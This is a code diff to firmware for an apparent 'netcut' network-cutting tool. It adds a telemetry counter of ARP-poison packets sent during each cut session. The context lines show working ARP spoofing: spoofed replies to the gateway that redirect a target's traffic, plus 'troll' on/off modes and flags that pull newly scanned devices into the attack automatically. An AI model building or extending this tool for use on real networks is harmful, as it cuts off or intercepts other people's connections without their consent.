@@ -34,6 +34,10 @@ static ip4_addr_t s_gatewayIP = {0};
 static unsigned long s_trollOfflineMs = NETCUT_TROLL_DEFAULT_OFFLINE_MS;
 static unsigned long s_trollOnlineMs = NETCUT_TROLL_DEFAULT_ONLINE_MS;
 
+// ARP-poison packets injected, exposed to the companion telemetry (wifi_api.cpp).
+// Reset at the start of each API cut; a rising value means the cut is live.
+volatile uint32_t netcutArpSent = 0;
+
 // Auto-cut/troll flags: newly scanned devices auto-join the attack
 static bool s_cutAllActive = false;
 static bool s_trollAllActive = false;
@@ -351,6 +355,8 @@ void netcutPoisonDevice(int idx, int burstCount) {
 
     // Poison gateway: "Target IP = MY MAC"
     _sendARP(iface, s_gatewayMAC, s_myMAC, devIP, s_gatewayMAC, gwIP, ARP_REPLY, burstCount);
+
+    netcutArpSent += (uint32_t)burstCount * 2; // two _sendARP bursts above (target + gateway)
 }
 
 // ============================================
@@ -434,6 +440,7 @@ bool netcutApiCutTarget(const String &target) {
     }
     // The companion app targets netcut by MAC (how NetCut identifies a host);
     // also accept a dotted-quad IP. Pick the match mode from the arg shape.
+    netcutArpSent = 0; // fresh count for this cut session (telemetry)
     IPAddress tgtIp;
     bool byIp = tgtIp.fromString(target);
     String tgtMac = target;
